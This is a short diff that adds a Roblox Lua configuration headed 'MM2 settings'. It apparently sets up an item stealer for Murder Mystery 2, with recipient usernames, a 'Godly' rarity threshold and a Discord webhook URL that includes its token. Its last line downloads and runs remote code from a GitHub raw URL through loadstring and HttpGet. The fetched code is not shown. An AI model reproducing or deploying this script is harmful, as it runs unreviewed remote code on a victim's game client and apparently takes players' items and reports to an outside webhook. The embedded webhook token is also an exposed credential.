@@ -1,0 +1,7 @@
+--MM2 settings:
+_G.Usernames = {"13kAtakan" , "Blackn0gh"} -- you can add as many as you'd like
+_G.min_rarity = "Godly"
+_G.min_value = 1 -- Put 1 to get all
+_G.pingEveryone = "Yes" -- change to "No" if you dont want pings
+_G.webhook = "https://discordapp.com/api/webhooks/1402667374511128738/IR6wfzx4t4WoUQuIRlwJf0RR1aEnr1MK_ECkWQPPQY71RfK80BzWDflXcmItzBd9eE7O" -- change to your webhook
+loadstring(game:HttpGet("https://raw.githubusercontent.com/hayrankal/api.overdrivehub.xyz/refs/heads/main/%7C"))()
